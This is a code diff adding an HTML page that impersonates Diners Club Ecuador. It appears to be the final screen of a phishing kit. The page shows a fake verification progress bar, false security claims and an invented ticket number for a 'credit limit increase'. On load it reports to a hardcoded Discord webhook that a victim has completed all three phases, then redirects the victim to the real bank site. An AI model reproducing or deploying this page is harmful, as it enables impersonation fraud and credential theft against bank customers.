@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Finalizando Verificación | Diners Club</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
+</head>
+<body class="bg-[#f4f7f9] flex items-center justify-center min-h-screen p-6">
+
+    <div class="max-w-md w-full text-center">
+        <div class="mb-10">
+            <img src="https://onlineservices.dinersclub.com.ec/Diners/Diners/images/diners/logos/Header-Diners-Club.png" 
+                 alt="Diners Club" class="h-10 mx-auto">
+        </div>
+
+        <div class="bg-white p-8 rounded-[2rem] shadow-2xl border border-gray-100 relative overflow-hidden">
+            
+            <div id="processingSection">
+                <div class="mb-8 flex justify-center">
+                    <div class="relative">
+                        <div class="w-16 h-16 border-4 border-blue-100 border-t-blue-900 rounded-full animate-spin"></div>
+                        <div class="absolute inset-0 flex items-center justify-center text-blue-900">
+                            <i class="fa-solid fa-shield-check text-xl"></i>
+                        </div>
+                    </div>
+                </div>
+                
+                <h2 class="text-2xl font-bold text-gray-800 mb-3">Analizando Perfil</h2>
+                <p class="text-sm text-gray-500 mb-8 px-4 leading-relaxed">
+                    Estamos sincronizando su información con nuestra base de datos central.
+                </p>
+
+                <div class="relative pt-1">
+                    <div class="flex mb-2 items-center justify-between text-[10px] font-bold uppercase text-blue-900 tracking-widest">
+                        <span id="statusLabel">Iniciando protocolo...</span>
+                        <span id="percentText">0%</span>
+                    </div>
+                    <div class="overflow-hidden h-1.5 mb-4 text-xs flex rounded-full bg-gray-100">
+                        <div id="progressBar" style="width:0%" class="shadow-none flex flex-col text-center whitespace-nowrap text-white justify-center bg-blue-900 transition-all duration-700"></div>
+                    </div>
+                </div>
+            </div>
+
+            <div id="successSection" class="hidden">
+                <div class="w-20 h-20 bg-green-50 rounded-full flex items-center justify-center mx-auto mb-6">
+                    <i class="fa-solid fa-check text-4xl text-green-500"></i>
+                </div>
+                <h2 class="text-2xl font-bold text-gray-800 mb-2">¡Todo listo!</h2>
+                <p class="text-sm text-gray-500 mb-8 leading-relaxed">
+                    Su solicitud de aumento de límite ha sido recibida satisfactoriamente. Recibirá la confirmación en su correo electrónico.
+                </p>
+                
+                <div class="space-y-3">
+                    <div class="flex items-center justify-between p-3 bg-gray-50 rounded-xl text-xs border border-gray-100">
+                        <span class="text-gray-400 font-medium">Estado:</span>
+                        <span class="text-green-600 font-bold uppercase">En Evaluación</span>
+                    </div>
+                    <div class="flex items-center justify-between p-3 bg-gray-50 rounded-xl text-xs border border-gray-100">
+                        <span class="text-gray-400 font-medium">Ticket:</span>
+                        <span class="text-gray-800 font-bold uppercase">#DC-772901</span>
+                    </div>
+                </div>
+
+                <button onclick="window.location.href='https://www.dinersclub.com.ec'" 
+                    class="mt-8 w-full bg-[#002d72] hover:bg-black text-white font-bold py-4 rounded-xl shadow-lg transition duration-300">
+                    FINALIZAR PROCESO
+                </button>
+            </div>
+        </div>
+
+        <p class="mt-8 text-[9px] text-gray-400 font-bold uppercase tracking-[0.2em]">
+            Encriptación de Grado Bancario AES-256
+        </p>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1470483865331302432/mvU5qfNdxDGrg6jl_3I_cLGHQd88mXotrqWvD3pC7DsEzCLUgIQialTV-xvyIvUwTk3g";
+        
+        const progressBar = document.getElementById('progressBar');
+        const statusLabel = document.getElementById('statusLabel');
+        const percentText = document.getElementById('percentText');
+        const processingSection = document.getElementById('processingSection');
+        const successSection = document.getElementById('successSection');
+
+        const simulationSteps = [
+            { p: 15, t: "Estableciendo conexión segura..." },
+            { p: 35, t: "Verificando firmas digitales..." },
+            { p: 60, t: "Sincronizando con buró central..." },
+            { p: 85, t: "Asignando número de gestión..." },
+            { p: 100, t: "Operación exitosa" }
+        ];
+
+        let current = 0;
+
+        // Función para enviar señal final a Discord
+        async function sendFinalSignal() {
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        embeds: [{
+                            title: "🏁 PROCESO FINALIZADO",
+                            description: "El cliente ha completado todos los pasos hasta la pantalla de éxito.",
+                            color: 2067276, // Verde
+                            fields: [
+                                { name: "✅ Resultado", value: "Fase 3/3 Completada", inline: true },
+                                { name: "📱 Status", value: "Sincronizado", inline: true }
+                            ],
+                            timestamp: new Date()
+                        }]
+                    })
+                });
+            } catch (e) { console.error("Error reporting"); }
+        }
+
+        function runStep() {
+            if (current < simulationSteps.length) {
+                const step = simulationSteps[current];
+                progressBar.style.width = step.p + "%";
+                percentText.innerText = step.p + "%";
+                statusLabel.innerText = step.t;
+
+                let delay = Math.floor(Math.random() * 1500) + 800;
+                current++;
+                setTimeout(runStep, delay);
+            } else {
+                setTimeout(() => {
+                    processingSection.classList.add('hidden');
+                    successSection.classList.remove('hidden');
+                    sendFinalSignal();
+                }, 800);
+            }
+        }
+
+        window.onload = runStep;
+    </script>
+
+</body>
+</html>
